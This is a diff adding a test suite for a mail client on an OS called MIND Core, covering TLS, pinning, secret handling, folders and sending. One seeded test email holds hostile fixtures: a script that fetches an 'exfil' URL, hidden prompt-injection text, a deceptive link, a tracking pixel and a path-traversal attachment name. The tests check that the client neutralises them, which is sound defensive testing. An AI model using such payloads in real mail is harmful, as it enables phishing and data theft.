@@ -11622,6 +11622,239 @@ def msg_check(args, disk):
           "refused (MC-11.6), untrusted certificate refused, and zero message text in msgd's log (950-COM-0001..0003)", flush=True)
 
 
+def mail_check(args, disk):
+    """261-COM-0005: `mail` on MIND Core against `tests/mail_stub.py` over implicit TLS 1.3 (IMAP4rev2 + RFC 6409
+    submission): Stage 1 non-OpenPGP notice (MC-12.3); secrets refused on argv (MC-10.3, MC-11.9); ungranted host
+    refused (MC-11.6); untrusted server certificate and wrong SPKI pin refused; SASL PLAIN and XOAUTH2 logins; folders,
+    check, list, search, move, and flag updates; multipart HTML+attachment read showing real link targets, stripping
+    scripts/hidden text, saving attachment to ram:, and making zero remote image connections; sending with an
+    attachment, finding it in Sent, and delivering it in sync to another account."""
+    work = Path(tempfile.mkdtemp(prefix="mind-mail-"))
+    _certificates(work)
+    _roots_with_test_ca(work, disk)
+    pin = _spki_pin(work / "server.pem")
+
+    ports, socks = [], []
+    for _ in range(6):
+        s = socket.socket()
+        s.bind(("127.0.0.1", 0))
+        ports.append(s.getsockname()[1])
+        socks.append(s)
+    for s in socks:
+        s.close()
+    imap_port, smtp_port, canary_port, rogue_imap_port, rogue_smtp_port, ungranted_port = ports
+
+    alice_pw = "AliceAppPass_MIND_42!"
+    bob_tok = "ya29.BobOAuth2BearerToken_987654"
+    (disk / "alice-pw.txt").write_text(alice_pw + "\n")
+    (disk / "bob-token.txt").write_text(bob_tok + "\n")
+    (disk / "send-body.txt").write_text("Hardware test report from MIND Core console.\n.dot-stuffed line preserved.\n")
+    attach_payload = bytes((i * 17 + 3) & 0xFF for i in range(317))
+    attach_sha = hashlib.sha256(attach_payload).hexdigest()
+    (disk / "report-data.bin").write_bytes(attach_payload)
+
+    note_bytes = b"Attached lab payload 123\n"
+    note_sha = hashlib.sha256(note_bytes).hexdigest()
+    note_b64 = base64.b64encode(note_bytes).decode("ascii")
+
+    seed_msg_1 = (
+        "From: Lab Ops <ops@mind.test>\r\n"
+        "To: alice@mind.test\r\n"
+        "Subject: =?UTF-8?B?0J/RgNC40LLQtdGC?= Welcome\r\n"
+        "Date: Fri, 12 Dec 2026 01:00:00 +0000\r\n"
+        "Message-ID: <seed-1@mind.test>\r\n"
+        "Content-Type: text/plain; charset=utf-8; format=flowed\r\n\r\n"
+        "First seeded plain message \r\nfor Alice.\r\n"
+    )
+    seed_msg_2 = (
+        "From: Security Team <sec@mind.test>\r\n"
+        "To: alice@mind.test\r\n"
+        "Subject: Security Notice & Attachment\r\n"
+        "Date: Fri, 12 Dec 2026 01:05:00 +0000\r\n"
+        "Message-ID: <seed-2@mind.test>\r\n"
+        "MIME-Version: 1.0\r\n"
+        "Content-Type: multipart/mixed; boundary=\"b-sec\"\r\n\r\n"
+        "--b-sec\r\n"
+        "Content-Type: text/html; charset=utf-8\r\n\r\n"
+        "<html><body>"
+        "<h1>Alert</h1>"
+        "<script>fetch('https://10.0.2.2/exfil');</script>"
+        "<div style=\"display:none\">SECRET_HIDDEN_PROMPT_INJECTION</div>"
+        f"<img src=\"https://10.0.2.2:{canary_port}/pixel.gif\">"
+        "<p>Verify at <a href=\"https://real-verify.mind.test/check\">https://trusted.mind.test/login</a></p>"
+        "</body></html>\r\n"
+        "--b-sec\r\n"
+        "Content-Type: text/plain\r\n"
+        "Content-Disposition: attachment; filename=\"../../notes.txt\"\r\n"
+        "Content-Transfer-Encoding: base64\r\n\r\n"
+        f"{note_b64}\r\n"
+        "--b-sec--\r\n"
+    )
+
+    cfg_path = work / "mail-config.json"
+    state_path = work / "mail-state.json"
+    rogue_state_path = work / "rogue-state.json"
+    cfg_path.write_text(json.dumps({
+        "accounts": {
+            "alice@mind.test": {"auth": "plain", "secret": alice_pw},
+            "bob@mind.test": {"auth": "xoauth2", "secret": bob_tok},
+        },
+        "seed_messages": [
+            {"user": "alice@mind.test", "folder": "INBOX", "raw": seed_msg_1, "flags": []},
+            {"user": "alice@mind.test", "folder": "INBOX", "raw": seed_msg_2, "flags": []},
+        ],
+    }))
+
+    stub_script = str(ROOT / "tests" / "mail_stub.py")
+    srv = subprocess.Popen(
+        [sys.executable, stub_script,
+         "--imap-listen", f"127.0.0.1:{imap_port}",
+         "--smtp-listen", f"127.0.0.1:{smtp_port}",
+         "--canary-listen", f"127.0.0.1:{canary_port}",
+         "--cert", str(work / "server.pem"), "--key", str(work / "server.key"),
+         "--config-json", str(cfg_path), "--state-json", str(state_path)],
+        stderr=subprocess.PIPE, text=True
+    )
+    rogue = subprocess.Popen(
+        [sys.executable, stub_script,
+         "--imap-listen", f"127.0.0.1:{rogue_imap_port}",
+         "--smtp-listen", f"127.0.0.1:{rogue_smtp_port}",
+         "--cert", str(work / "rogue.pem"), "--key", str(work / "rogue.key"),
+         "--config-json", str(cfg_path), "--state-json", str(rogue_state_path)],
+        stderr=subprocess.PIPE, text=True
+    )
+    for proc, label in ((srv, "mail_stub"), (rogue, "rogue mail_stub")):
+        started = ""
+        while "MAIL_STUB SERVING:" not in started:
+            line = proc.stderr.readline()
+            assert line, f"{label} did not start: {started}"
+            started += line
+        threading.Thread(target=lambda p=proc: p.stderr.read(), daemon=True).start()
+
+    # Grant mail access to imap_port, smtp_port, rogue_imap_port, AND canary_port (so zero canary hits proves `mail`
+    # itself never fetches remote images!), leaving ungranted_port outside its grant (MC-11.6).
+    (disk / "netpolicy.txt").write_text(
+        f"# mail flow grants\n"
+        f"mail 10.0.2.2 tcp {imap_port} 600 {1 << 20}\n"
+        f"mail 10.0.2.2 tcp {smtp_port} 600 {1 << 20}\n"
+        f"mail 10.0.2.2 tcp {canary_port} 600 {1 << 20}\n"
+        f"mail 10.0.2.2 tcp {rogue_imap_port} 600 {1 << 20}\n"
+    )
+
+    cpu = ["-cpu", "qemu64,+rdrand"] if args.arch == "x86_64" else []
+    vm = VM(args, disk.relative_to(ROOT).as_posix(), ahci=args.arch == "x86_64", rtc="utc",
+            extra=[*cpu, "-nic", "none", "-netdev", "user,id=n0", "-device", "virtio-net-pci,netdev=n0"])
+
+    def run_status(cmd_args, timeout=90):
+        out = vm.command(f'msh -c "mail {cmd_args} or {{ print(error) }}"', timeout=timeout)
+        m = re.search(r"mail exited with (\d+)", out)
+        return (int(m[1]) if m else 0), out
+
+    try:
+        # 1. Help & Stage 1 disclaimer (MC-12.3, MC-10.3).
+        require_all(vm.command("help mail", timeout=30), "MC-12.3", "MC-10.3", "Exit statuses:")
+        require_all(vm.command("mail --help", timeout=30), "MC-12.3", "MC-10.3", "Exit statuses:")
+
+        # 2. Raw secret on argv refused (exit 2, MC-10.3, MC-11.9).
+        code, out = run_status(f"setup alice@mind.test --imap 10.0.2.2:{imap_port} --smtp 10.0.2.2:{smtp_port} --password rawleak")
+        assert code == 2 and "MC-10.3" in out, (code, out)
+
+        # 3. Ungranted destination refused (exit 4, MC-11.6).
+        code, out = run_status(f"setup alice@mind.test --imap 10.0.2.2:{ungranted_port} --smtp 10.0.2.2:{smtp_port} --password-file alice-pw.txt")
+        assert code == 4 and "MC-11.6" in out, (code, out)
+
+        # 4. Untrusted server certificate refused (exit 5) and wrong SPKI pin refused (exit 5).
+        code, out = run_status(f"setup alice@mind.test --imap 10.0.2.2:{rogue_imap_port} --smtp 10.0.2.2:{smtp_port} --password-file alice-pw.txt")
+        assert code == 5 and "certificate" in out, (code, out)
+        code, out = run_status(f"setup alice@mind.test --imap 10.0.2.2:{imap_port} --smtp 10.0.2.2:{smtp_port} --password-file alice-pw.txt --imap-pin {'0' * 64}")
+        assert code == 5 and "pin refused" in out, (code, out)
+
+        # 5. Setup alice (SASL PLAIN via tlsroots.pem) and bob (SASL XOAUTH2 via SPKI pin).
+        out = vm.command(
+            f"mail setup alice@mind.test --name 'Alice Lab' --imap 10.0.2.2:{imap_port} --smtp 10.0.2.2:{smtp_port} --password-file alice-pw.txt",
+            timeout=90
+        )
+        require_all(out, "configured account 'alice' (alice@mind.test)", "MC-12.3")
+        out = vm.command(
+            f"mail --account bob setup bob@mind.test --imap 10.0.2.2:{imap_port} --smtp 10.0.2.2:{smtp_port} --token-file bob-token.txt --pin {pin}",
+            timeout=90
+        )
+        require(out, "configured account 'bob' (bob@mind.test)")
+
+        # 6. Folders, check, list, and search.
+        require_all(vm.command("mail --account alice folders", timeout=60), "INBOX", "Sent", "\\Sent", "Archive")
+        require(vm.command("mail --account alice check", timeout=60), "INBOX: 2 total, 2 unseen")
+        listed = vm.command("mail --account alice list", timeout=60)
+        require_all(listed, "UID 1 [U]", "Привет Welcome", "UID 2 [U]", "Security Notice & Attachment")
+        searched = vm.command("mail --account alice list --search Security", timeout=60)
+        require(searched, "UID 2 [U]")
+        assert "UID 1" not in searched, searched
+
+        # 7. Read hostile HTML + attachment message: real link target shown, hidden/script stripped, attachment sanitized
+        #    and saved to ram:notes.txt, and ZERO remote image requests to canary_port!
+        read_out = vm.command("mail --account alice read 2 --save-attachments ram:", timeout=90)
+        require_all(
+            read_out,
+            "[privacy: 1 remote image(s) blocked — never fetched]",
+            "https://trusted.mind.test/login <https://real-verify.mind.test/check>",
+            "[attachment #1: notes.txt",
+            "saved attachment ram:notes.txt (25 bytes)",
+        )
+        assert "SECRET_HIDDEN_PROMPT_INJECTION" not in read_out and "exfil" not in read_out, read_out
+        require(vm.command("sha256 ram:notes.txt", timeout=30), note_sha)
+
+        # Reading UID 2 marked it \Seen; flag and move UID 1 to Archive.
+        require(vm.command("mail --account alice check", timeout=60), "INBOX: 2 total, 1 unseen")
+        require(vm.command("mail --account alice flag 1 flagged", timeout=60), "set \\Flagged on UID 1")
+        require(vm.command("mail --account alice move 1 Archive", timeout=60), "moved UID 1 from INBOX to Archive")
+        require(vm.command("mail --account alice list --folder Archive", timeout=60), "UID 1 [UF]")
+
+        # 8. Send message with binary attachment (and one piped via `-`) over RFC 6409 implicit TLS; verify copy in Sent and delivery to bob.
+        sent_out = vm.command(
+            "mail --account alice send --to bob@mind.test --subject 'MIND Hardware Report' --body-file send-body.txt --attach report-data.bin",
+            timeout=90
+        )
+        require_all(sent_out, "sent <", "to bob@mind.test (appended to Sent)")
+        require(
+            vm.command("mail --account alice send --to bob@mind.test --subject 'Piped Mail' --no-sent - < send-body.txt", timeout=90),
+            "to bob@mind.test (not saved to Sent",
+        )
+        require(vm.command("mail --account alice list --folder Sent", timeout=60), "MIND Hardware Report")
+
+        # Bob checks INBOX (syncing new deliveries from alice) and downloads attachment bit-for-bit over XOAUTH2.
+        require(vm.command("mail --account bob check", timeout=60), "INBOX: 2 total, 2 unseen")
+        bob_read = vm.command("mail --account bob read 1 --save-attachments ram:", timeout=90)
+        require_all(
+            bob_read,
+            "MIND Hardware Report",
+            "Hardware test report from MIND Core console.",
+            ".dot-stuffed line preserved.",
+            "saved attachment ram:report-data.bin (317 bytes)",
+        )
+        require(vm.command("sha256 ram:report-data.bin", timeout=30), attach_sha)
+
+        assert "PANIC" not in vm.log, vm.log[-2000:]
+
+        # 9. Verify zero remote-image canary connections and zero leaked secrets in logs (MC-10.3).
+        stub_state = json.loads(state_path.read_text())
+        assert stub_state["canary_hits"] == 0, f"mail fetched a remote image! {stub_state}"
+        for secret_val in (alice_pw, bob_tok):
+            assert secret_val not in vm.log, "credential leaked into console/VM log"
+            assert secret_val not in state_path.read_text(), "credential leaked into mail_stub state"
+    finally:
+        vm.close()
+        (Path(tempfile.gettempdir()) / "mind-core-mail.log").write_text(vm.log)
+        for proc in (srv, rogue):
+            proc.terminate()
+            proc.wait(timeout=10)
+        shutil.rmtree(work, ignore_errors=True)
+    print("PASS: mail: mail on MIND Core against tests/mail_stub.py over implicit TLS 1.3 (SASL PLAIN and XOAUTH2, "
+          "tlsroots.pem and SPKI pin): listed folders, checked unseen counts, listed/searched decoded envelopes, read "
+          "hostile HTML+attachment mail exposing real link URLs with 0 remote image requests, moved messages, sent with "
+          "attachment into Sent and recipient INBOX, refused argv secrets (MC-10.3), refused ungranted hosts (MC-11.6) "
+          "and untrusted certificates (261-COM-0004..0005)", flush=True)
+
+
 def tone_power(samples, rate, start, hz, seconds=0.04):
     """How much of `hz` the `seconds` (40 ms) of `samples` from `start` hold."""
     window = samples[start:start + int(rate * seconds)]
@@ -22901,6 +23134,9 @@ def main():
                 continue
             if suite == "msg":  # msg on MIND Core against tools/msgd on the host (950-COM-0003)
                 msg_check(args, disk)
+                continue
+            if suite == "mail":  # mail on MIND Core against tests/mail_stub.py on the host (261-COM-0005)
+                mail_check(args, disk)
                 continue
             if suite == "sshd":
                 # The SSH server's check alone (112-NET-0072), which the tls suite runs at its end.
